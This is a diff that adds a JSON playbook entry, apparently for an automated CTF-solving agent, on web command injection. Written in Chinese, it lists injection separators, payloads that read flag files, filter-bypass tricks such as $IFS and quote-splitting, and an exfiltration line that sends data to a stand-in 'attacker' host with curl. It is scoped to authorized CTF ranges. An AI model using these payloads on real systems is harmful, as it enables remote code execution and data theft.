@@ -1,0 +1,34 @@
+{
+  "id": "web-command-injection-basic-playbook",
+  "title": "命令注入：直接从入口到读 flag 的最短路径 + WAF 绕过",
+  "category": "web-command-injection",
+  "tags": ["web", "rce", "command", "命令注入", "cmd", "system", "exec", "管道", "flag", "ping", "target"],
+  "triggers": [
+    "command injection",
+    "命令注入",
+    "rce",
+    "\\bcmd=",
+    "\\bPING\\b",
+    "ping 的地址",
+    "placeholder=.*ping",
+    "\\btarget\\b",
+    "system\\s*\\(",
+    "exec\\s*\\(",
+    "shell",
+    "注入.*flag"
+  ],
+  "skill": "command-template-injection",
+  "budget": 6,
+  "playbook": [
+    "先确认命令执行点与注入分隔符：在参数里试 `;id`、`|id`、`||id`、`&id`、`\\nid`、反引号、`$(id)`，观察回显或延时",
+    "能回显时直接读 flag：`;cat /flag`、`;cat /flag.txt`、`;cat /tmp/flag`、`;cat /work/flag`、`;ls /`、`;find / -name '*flag*' 2>/dev/null`",
+    "PING 表单（输入地址后回显在 `<pre>`/`<textarea>`）：先发 `target=;id`，在 `<pre>` 里看到 `uid=` 即命中；再 `target=;cat /flag`。**输出在 `<pre>` 里，必须看正文内容，不能只比页面长度**",
+    "空格/关键词被过滤时：`$IFS` 或 `%09`(制表符) 替代空格、`c\\at`/`ca''t`/`c\"a\"t` 拆分关键词、`\\` 转义、`${PATH:0:1}` 拼接",
+    "无回显（盲注）时用延时或带外：`;sleep 5` 看是否延迟、`;curl http://attacker/x?c=$(cat /flag)` 外带",
+    "一次只换一个绕过维度；同一 payload 连续失败就换分隔符/编码，不要原样重发",
+    "拿到 flag 后立即 final_answer，不要继续扩大扫描"
+  ],
+  "lesson": "命令注入题最快路径：先用 `;id` 确认分隔符与回显，再 `;cat <flag路径>` 读文件。空格被过滤用 `$IFS`/`%09`；关键词被过滤用 `c\\\\at`/引号拆分/环境变量拼接。盲注走 `sleep 5` 延时或外带。关键：同一 payload 失败就换维度，绝不原样重发。",
+  "applicability": "授权 CTF 靶场中参数进入 shell/system/exec/反引号等命令执行点的情况。",
+  "status": "curated"
+}
